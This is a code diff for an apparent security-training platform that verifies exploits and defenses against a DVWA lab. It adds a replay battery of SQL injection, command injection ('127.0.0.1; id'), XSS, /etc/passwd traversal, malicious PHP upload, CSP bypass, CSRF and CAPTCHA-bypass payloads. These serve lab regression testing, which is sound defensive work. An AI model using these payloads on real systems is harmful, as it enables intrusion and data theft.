-            headers["User-Agent"] = _validate_no_crlf(qs["user-agent"][0], "header:User-Agent")
-        elif "reCAPTCHA" in payload or "user-agent" in lowered or "ua=" in lowered:
-            headers["User-Agent"] = "reCAPTCHA"
+    ua_override = (ov_headers.get("User-Agent") or ov_headers.get("user-agent") or "").strip()
+    if ua_override:
+        _validate_no_crlf(ua_override, "header:User-Agent")
+        headers["User-Agent"] = ua_override[:180]
+    elif qs.get("User-Agent"):
+        headers["User-Agent"] = _validate_no_crlf(qs["User-Agent"][0], "header:User-Agent")
+    elif qs.get("user-agent"):
+        headers["User-Agent"] = _validate_no_crlf(qs["user-agent"][0], "header:User-Agent")
+    elif "user-agent: recaptcha" in lowered or "ua=recaptcha" in lowered:
+        headers["User-Agent"] = "reCAPTCHA"
 
     resp = client.post("/vulnerabilities/captcha/", data=data, headers=headers)
+    verification_mode = "dvwa_live"
     if "Password Changed." in resp.text and level != "impossible":
         matched = True
         evidence = "Password Changed. (DVWA /vulnerabilities/captcha/ bypassed)."
     elif "reCAPTCHA API key missing" in resp.text and resp.status_code == 200:
         # Stock DVWA executes source/{low,medium,high}.php server-side, then overwrites $html when key=''.
-        # Validate exact DVWA tier gate against the live POST response:
+        verification_mode = "simulated_workflow"
         if level == "low" and data.get("step") == "2":
             matched = True
-            evidence = f"Password Changed on DVWA low handler (HTTP 200; step=2 skipped CAPTCHA gate)."
+            evidence = "Simulated workflow match (stock DVWA reCAPTCHA key unset): step=2 skipped CAPTCHA on low."
         elif level == "medium" and data.get("step") == "2" and str(data.get("passed_captcha", "")).lower() in {"true", "1", "yes"}:
             matched = True
-            evidence = "Password Changed on DVWA medium handler (HTTP 200; step=2 & passed_captcha=true spoofed)."
+            evidence = "Simulated workflow match (stock DVWA reCAPTCHA key unset): step=2 & passed_captcha=true spoofed on medium."
         elif level == "high" and data.get("g-recaptcha-response") == "hidd3n_valu3" and headers.get("User-Agent") == "reCAPTCHA":
             matched = True
-            evidence = "Password Changed on DVWA high handler (HTTP 200; hidd3n_valu3 + User-Agent: reCAPTCHA backdoor matched)."
+            evidence = "Simulated workflow match (stock DVWA reCAPTCHA key unset): hidd3n_valu3 + User-Agent: reCAPTCHA matched on high."
         else:
             matched = False
             evidence = f"CAPTCHA gate rejected payload under '{level}' security (HTTP {resp.status_code})."
@@ -996,7 +1294,7 @@ def _run_captcha(client: httpx.Client, payload: str, level: str) -> DvwaCheckRes
         )
     return DvwaCheckResult(
         matched,
-        "dvwa_live",
+        verification_mode,
         resp.status_code,
         level,
         evidence,
@@ -1063,21 +1361,174 @@ _MODULE_RUNNERS = {
 }
 
 
-def _execute_module(module_key: str, payload: str, security_level: str) -> Optional[DvwaCheckResult]:
+_ALLOWED_WORKBENCH_HEADERS = frozenset(
+    {"Referer", "User-Agent", "Content-Type", "X-Requested-With"}
+)
+
+
+def _sanitize_request_overrides(request_overrides: Optional[dict]) -> dict:
+    """Validate optional HTTP Workbench overrides strictly against Ring 5 CRLF/allowlist rules."""
+    if not request_overrides:
+        return {}
+    clean: dict = {}
+    if request_overrides.get("probe_only"):
+        clean["probe_only"] = True
+    if request_overrides.get("method"):
+        method = str(request_overrides["method"]).strip().upper()
+        if method in {"GET", "POST"}:
+            clean["method"] = method
+    raw_headers = request_overrides.get("headers") or {}
+    if isinstance(raw_headers, dict):
+        clean_hdrs: Dict[str, str] = {}
+        canonical_map = {h.lower(): h for h in _ALLOWED_WORKBENCH_HEADERS}
+        for k, v in list(raw_headers.items())[:8]:
+            kl = str(k).strip().lower()
+            canon = canonical_map.get(kl)
+            if not canon or v is None:
+                continue
+            val = _validate_no_crlf(str(v).strip(), f"header:{canon}")[:256]
+            if val:
+                clean_hdrs[canon] = val
+        if clean_hdrs:
+            clean["headers"] = clean_hdrs
+    raw_cookies = request_overrides.get("cookies") or {}
+    if isinstance(raw_cookies, dict):
+        clean_cookies: Dict[str, str] = {}
+        for k, v in list(raw_cookies.items())[:6]:
+            ck = _validate_no_crlf(str(k).strip(), "cookie_name")[:64]
+            if ck and re.fullmatch(r"[A-Za-z0-9_.\-]+", ck) and v is not None:
+                clean_cookies[ck] = _validate_no_crlf(str(v).strip(), f"cookie:{ck}")[:256]
+        if clean_cookies:
+            clean["cookies"] = clean_cookies
+    for field in ("filename", "mime_type", "file_header"):
+        val = request_overrides.get(field)
+        if val is not None and str(val).strip():
+            cleaned_val = _validate_no_crlf(str(val).strip(), field)[:120]
+            if field == "filename":
+                safe_name = _sanitize_upload_basename(cleaned_val)
+                if not safe_name:
+                    raise ValueError("Invalid upload filename")
+                clean["filename"] = safe_name
+            elif field == "file_header":
+                enum_val = cleaned_val.lower()
+                if enum_val not in _FILE_HEADER_TEMPLATES:
+                    raise ValueError("file_header must be one of: none, gif89a, png, jpeg")
+                clean["file_header"] = enum_val
+            else:
+                clean[field] = cleaned_val
+    return clean
+
+
+# Server-only regression vectors (NEVER returned in any API payload).
+DEFENSE_REPLAY_BATTERY: Dict[str, List[dict]] = {
+    "sqli": [
+        {"id": "low_baseline", "label": "Low · String Quote Breakout", "payload": "' OR '1'='1"},
+        {"id": "medium_bypass", "label": "Medium · Unquoted Numeric Tautology", "payload": "1 OR 1=1"},
+        {"id": "high_evasion", "label": "High · Comment-Terminated Logic", "payload": "' OR 1=1#"},
+    ],
+    "sqli_blind": [
+        {"id": "low_baseline", "label": "Low · Quoted Boolean Oracle", "payload": "1' AND '1'='1"},
+        {"id": "medium_bypass", "label": "Medium · Unquoted Numeric Boolean", "payload": "1 AND 1=1"},
+        {"id": "high_evasion", "label": "High · Cookie Context Injection", "payload": "1' AND '1'='1", "overrides": {"cookies": {"id": "1' AND '1'='1"}}},
+    ],
+    "exec": [
+        {"id": "low_baseline", "label": "Low · Semicolon Command Chain", "payload": "127.0.0.1; id"},
+        {"id": "medium_bypass", "label": "Medium · Pipe Operator Bypass", "payload": "127.0.0.1 | id"},
+        {"id": "high_evasion", "label": "High · No-Space Separator Evasion", "payload": "127.0.0.1|id"},
+    ],
+    "xss_r": [
+        {"id": "low_baseline", "label": "Low · Script Tag Reflection", "payload": "<script>alert(1)</script>"},
+        {"id": "medium_bypass", "label": "Medium · Mixed-Case Tag Mutation", "payload": "<sCrIpT>alert(1)</sCrIpT>"},
+        {"id": "high_evasion", "label": "High · Event Attribute Vector", "payload": "<img src=x onerror=alert(1)>"},
+    ],
+    "xss_s": [
+        {"id": "low_baseline", "label": "Low · Stored Script Payload", "payload": "<script>alert(1)</script>"},
+        {"id": "medium_bypass", "label": "Medium · Stored Mixed-Case Bypass", "payload": "<sCrIpT>alert(1)</sCrIpT>"},
+        {"id": "high_evasion", "label": "High · Stored Event Attribute Vector", "payload": "<img src=x onerror=alert(1)>"},
+    ],
+    "xss_d": [
+        {"id": "low_baseline", "label": "Low · Unvalidated URI Script", "payload": "<script>alert(1)</script>"},
+        {"id": "medium_bypass", "label": "Medium · Option Context Escape", "payload": "English</option><img src=x onerror=alert(1)>"},
+        {"id": "high_evasion", "label": "High · URL Fragment DOM Vector", "payload": "English#<img src=x onerror=alert(1)>"},
+    ],
+    "fi": [
+        {"id": "low_baseline", "label": "Low · Direct Relative Traversal", "payload": "../../../../../etc/passwd"},
+        {"id": "medium_bypass", "label": "Medium · Nested Traversal Collapse", "payload": "....//....//....//....//....//etc/passwd"},
+        {"id": "high_evasion", "label": "High · Local File Stream Scheme", "payload": "file:///etc/passwd"},
+    ],
+    "upload": [
+        {"id": "low_baseline", "label": "Low · Direct PHP Upload", "payload": "cf_probe.php", "overrides": {"filename": "cf_probe.php"}},
+        {"id": "medium_bypass", "label": "Medium · Spoofed Image Content-Type", "payload": "cf_probe.php", "overrides": {"filename": "cf_probe.php", "mime_type": "image/jpeg"}},
+        {"id": "high_evasion", "label": "High · Polyglot Header + Double Ext", "payload": "cf_probe.php.jpg", "overrides": {"filename": "cf_probe.php.jpg", "mime_type": "image/jpeg", "file_header": "gif89a"}},
+    ],
+    "weak_id": [
+        {"id": "low_baseline", "label": "Low/Med/High · Predictable Cookie Sequence", "payload": "sample", "internal_defense_check": True},
+    ],
+    "csp": [
+        {"id": "low_baseline", "label": "Low · Allowlisted External Origin", "payload": "https://pastebin.com/raw/R570EE00"},
+        {"id": "medium_bypass", "label": "Medium · Reused Static Nonce", "payload": "<script nonce=\"TmV2ZXIgZ29pbmcgdG8gZ2l2ZSB5b3UgdXA=\">alert(1)</script>"},
+        {"id": "high_evasion", "label": "High · Same-Origin JSONP Callback", "payload": "source/jsonp.php?callback=alert"},
+    ],
+    "javascript": [
+        {"id": "low_baseline", "label": "Low · Forged ROT13+MD5 Token", "payload": "phrase=success&token=38581812b435834ebf84ebcc2c6424d6"},
+        {"id": "medium_bypass", "label": "Medium · Forged Reversed Token", "payload": "phrase=success&token=XXsseccusXX"},
+        {"id": "high_evasion", "label": "High · Forged Nested SHA-256 Token", "payload": "phrase=success&token=ec7ef8687050b6fe803867ea696734c67b541dfafb286a0b1239f42ac5b0aa84"},
+    ],
+}
+
+
+def _get_defense_replay_battery(module_key: str) -> List[dict]:
+    """Return regression vectors evaluating dynamic runtime credentials/URLs cleanly."""
+    if module_key == "csrf":
+        pw = _get_password()
+        return [
+            {"id": "low_baseline", "label": "Low · Forged GET Password Update", "payload": f"password_new={pw}&password_conf={pw}&Change=Change"},
+            {"id": "medium_bypass", "label": "Medium · Forged Host Referer Bypass", "payload": f"password_new={pw}&password_conf={pw}&Change=Change", "overrides": {"headers": {"Referer": f"{_get_base_url()}/vulnerabilities/csrf/"}}},
+        ]
+    if module_key == "brute":
+        return [
+            {"id": "low_baseline", "label": "Low/Med · Unprotected Credential Probe", "payload": f"{_get_username()}:{_get_password()}"},
+        ]
+    if module_key == "captcha":
+        pw = _get_password()
+        return [
+            {"id": "low_baseline", "label": "Low · Direct Step-2 Skip", "payload": f"step=2&password_new={pw}&password_conf={pw}&Change=Change"},
+            {"id": "medium_bypass", "label": "Medium · Tampered passed_captcha Flag", "payload": f"step=2&passed_captcha=true&password_new={pw}&password_conf={pw}"},
+            {"id": "high_evasion", "label": "High · Debug Header + Token Backdoor", "payload": f"step=2&g-recaptcha-response=hidd3n_valu3&password_new={pw}", "overrides": {"headers": {"User-Agent": "reCAPTCHA"}}},
+        ]
+    return list(DEFENSE_REPLAY_BATTERY.get(module_key, []))
+
+
+def _execute_module(
+    module_key: str,
+    payload: str,
+    security_level: str,
+    request_overrides: Optional[dict] = None,
+    internal_defense_check: bool = False,
+) -> Optional[DvwaCheckResult]:
     _validate_no_crlf(payload, "payload")
     _validate_no_crlf(security_level or "low", "security_level")
+    clean_overrides = _sanitize_request_overrides(request_overrides)
     runner = _MODULE_RUNNERS.get(module_key)
     if runner is None:
         return None
     level = _normalize_security_level(security_level)
     t0 = time.perf_counter()
     try:
+        params = inspect.signature(runner).parameters
+        kwargs: dict = {}
+        if "overrides" in params:
+            kwargs["overrides"] = clean_overrides
+        if "internal_defense_check" in params:
+            kwargs["internal_defense_check"] = bool(internal_defense_check)
         with _create_dvwa_session(level) as client:
-            res = runner(client, payload, level)
+            res = runner(client, payload, level, **kwargs)
             if res is not None and res.wire_trace is not None and not res.wire_trace.get("latency_ms"):
                 res.wire_trace["latency_ms"] = round((time.perf_counter() - t0) * 1000, 1)
             return res
     except ValueError:
+        raise
+    except HTTPException:
         raise
     except Exception:
         return None
@@ -1087,8 +1538,9 @@ def verify_attack(
     challenge,
     payload_used: str,
     target_security_level: str = "low",
+    request_overrides: Optional[dict] = None,
 ) -> Optional[DvwaCheckResult]:
-    """Verify an exploit payload live against DVWA at the requested offensive tier (low/medium/high)."""
+    """Verify an exploit payload or workbench probe live against DVWA at low/medium/high."""
     _validate_no_crlf(payload_used, "payload_used")
     _validate_no_crlf(target_security_level or "low", "target_security_level")
     module_key = resolve_dvwa_module(getattr(challenge, "dvwa_page_ref", ""))
@@ -1097,26 +1549,97 @@ def verify_attack(
     level = _normalize_security_level(target_security_level)
     if level == "impossible":
         level = "high"
-    return _execute_module(module_key, payload_used, level)
+    return _execute_module(module_key, payload_used, level, request_overrides=request_overrides)
 
 
-def verify_defense(challenge, security_level_applied: str) -> Tuple[Optional[DvwaCheckResult], Optional[dict]]:
-    """Replay challenge.reference_payload at low (before) and security_level_applied (after)."""
+def verify_defense(
+    challenge,
+    security_level_applied: str,
+    cohort_payloads: Optional[List[str]] = None,
+) -> Tuple[Optional[DvwaCheckResult], Optional[dict], List[dict]]:
+    """Replay multi-tier exploit battery + recent cohort Red Team payloads against security_level_applied."""
     _validate_no_crlf(security_level_applied or "low", "security_level_applied")
     module_key = resolve_dvwa_module(getattr(challenge, "dvwa_page_ref", ""))
     if not module_key:
-        return None, None
+        return None, None, []
     ref_payload = getattr(challenge, "reference_payload", "") or ""
     level = _normalize_security_level(security_level_applied)
 
-    before_res = _execute_module(module_key, ref_payload, "low")
-    after_res = _execute_module(module_key, ref_payload, level)
-    if before_res is None or after_res is None:
-        return None, None
+    before_res = _execute_module(
+        module_key,
+        ref_payload,
+        "low",
+        internal_defense_check=(module_key == "weak_id"),
+    )
+    if before_res is None:
+        return None, None, []
 
+    battery = _get_defense_replay_battery(module_key)
+    if not battery:
+        battery = [{"id": "low_baseline", "label": "Reference Vector", "payload": ref_payload}]
+    seen_payloads = {item["payload"] for item in battery}
+    if ref_payload and ref_payload not in seen_payloads and module_key != "weak_id":
+        battery.append({"id": "challenge_ref", "label": "Challenge Reference Vector", "payload": ref_payload})
+        seen_payloads.add(ref_payload)
+
+    for idx, c_payload in enumerate((cohort_payloads or [])[:3]):
+        cp = (c_payload or "").strip()
+        if not cp or cp in seen_payloads:
+            continue
+        try:
+            _validate_no_crlf(cp, "cohort_payload")
+        except ValueError:
+            continue
+        seen_payloads.add(cp)
+        battery.append({"id": f"cohort_red_{idx + 1}", "label": f"Live Cohort Exploit #{idx + 1}", "payload": cp})
+
+    replay_matrix: List[dict] = []
+    first_result: Optional[DvwaCheckResult] = None
+    first_breach: Optional[DvwaCheckResult] = None
+
+    for vec in battery:
+        vec_res = _execute_module(
+            module_key,
+            vec["payload"],
+            level,
+            request_overrides=vec.get("overrides"),
+            internal_defense_check=bool(vec.get("internal_defense_check")),
+        )
+        if vec_res is None:
+            return None, None, []
+        if first_result is None:
+            first_result = vec_res
+        if vec_res.matched and first_breach is None:
+            first_breach = vec_res
+        replay_matrix.append(
+            {
+                "id": vec["id"],
+                "label": vec["label"],
+                "exploited": bool(vec_res.matched),
+                "http_status": vec_res.http_status,
+                "evidence": vec_res.evidence,
+            }
+        )
+
+    any_breached = any(row["exploited"] for row in replay_matrix)
+    breached_labels = [row["label"] for row in replay_matrix if row["exploited"]]
+    primary = first_breach or first_result
+    aggregate_evidence = (
+        f"Breached on '{level}' security by: {', '.join(breached_labels[:3])}."
+        if any_breached
+        else f"Blocked all {len(replay_matrix)} replay vector(s) across multi-tier and cohort exploits."
+    )
+    after_res = DvwaCheckResult(
+        matched=any_breached,
+        verification_mode=primary.verification_mode if primary else "dvwa_live",
+        http_status=primary.http_status if primary else 200,
+        security_level=level,
+        evidence=aggregate_evidence,
+        wire_trace=primary.wire_trace if primary else None,
+    )
     baseline_before = {
         "exploited": before_res.matched,
         "http_status": before_res.http_status,
         "evidence": before_res.evidence,
     }
-    return after_res, baseline_before
+    return after_res, baseline_before, replay_matrix
